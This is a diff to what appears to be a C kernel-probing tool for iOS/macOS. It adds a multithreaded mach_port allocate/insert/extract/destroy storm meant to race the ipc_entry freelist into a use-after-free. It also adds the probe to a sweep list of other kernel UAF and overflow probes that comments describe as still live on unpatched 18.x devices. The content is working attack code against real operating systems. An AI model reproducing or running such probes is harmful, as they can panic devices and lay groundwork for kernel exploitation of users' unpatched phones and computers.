@@ -3313,6 +3313,65 @@ static void ipctab_probe(void)
     log_line("[i] ipctab: done\n");
 }
 
+// ===== ipc_entry/ipc_misc freelist churn (112517/112516/112514 family) =====
+// 27.2 added NULL-guards on ipc_entry/ipc_misc freelist pops; pre-fix the
+// freelist unlink can hand out a half-torn entry -> UAF/type confusion.
+// Pure mach_port alloc/destroy/insert/extract storm across threads.
+// May panic.
+static volatile int ipcf_stop;
+static volatile unsigned long ipcf_ops;
+
+static void *ipcf_worker(void *arg)
+{
+    long id = (long)arg;
+    mach_port_t p, q;
+    unsigned long local = 0;
+    while (!ipcf_stop) {
+        if (mach_port_allocate(mach_task_self(),
+                MACH_PORT_RIGHT_RECEIVE, &p) == KERN_SUCCESS) {
+            local++;
+            mach_port_insert_right(mach_task_self(), p, p,
+                                   MACH_MSG_TYPE_MAKE_SEND);
+            local++;
+            // extract + destroy mid-flight races freelist reuse
+            mach_port_extract_right(mach_task_self(), p, p,
+                                    MACH_MSG_TYPE_MOVE_SEND, &q, NULL);
+            local++;
+            mach_port_mod_refs(mach_task_self(), p,
+                               MACH_PORT_RIGHT_RECEIVE, -1);
+            if (q != MACH_PORT_NULL)
+                mach_port_mod_refs(mach_task_self(), q,
+                                   MACH_PORT_RIGHT_SEND, -1);
+            local++;
+        }
+        if ((local & 0x3FF) == 0) {
+            __sync_fetch_and_add(&ipcf_ops, local);
+            local = 0;
+        }
+    }
+    __sync_fetch_and_add(&ipcf_ops, local);
+    return NULL;
+}
+
+static void ipcfree_probe(void)
+{
+    log_line("[i] ipcf: ipc_entry freelist churn start\n");
+    ipcf_stop = 0;
+    ipcf_ops = 0;
+    pthread_t th[12];
+    int nth = 0;
+    for (long i = 0; i < 12; i++)
+        pthread_create(&th[nth++], NULL, ipcf_worker, (void *)i);
+    for (int t = 0; t < 6 && !ipcf_stop; t++) {
+        sleep(5);
+        sum_line("ipcf: t=%ds ops=%lu", (t + 1) * 5, ipcf_ops);
+    }
+    ipcf_stop = 1;
+    for (int i = 0; i < nth; i++) pthread_join(th[i], NULL);
+    sum_line("ipcf: done ops=%lu - PANIC=hit", ipcf_ops);
+    log_line("[i] ipcf: done\n");
+}
+
 // ===== CVE-2026-86916: IGMP/multicast ip_msource UAF =====
 // Kernel UAF fixed ONLY in iOS 26.7/27 + macOS - never backported to
 // 18.x, so live on 18.7.8. ip_msource RB-tree nodes (kalloc.48) freed
@@ -5662,6 +5721,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(hidfp_uaf_probe);   // 28992 FastPath sel2/sel1 lifecycle race - may panic
         SWEEP_PHASE(ipctab_probe);      // ipc port-request table OOB race (27.2 fix wave) - may panic
         SWEEP_PHASE(igmp_uaf_probe);    // 86916 multicast ip_msource UAF (live on ALL 18.x) - may panic
+        SWEEP_PHASE(ipcfree_probe);     // 112517/112516/112514 ipc freelist churn (27.2 wave) - may panic
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ave2_64747_probe);  // 64747 macOS->iOS wire-format create/configure probe
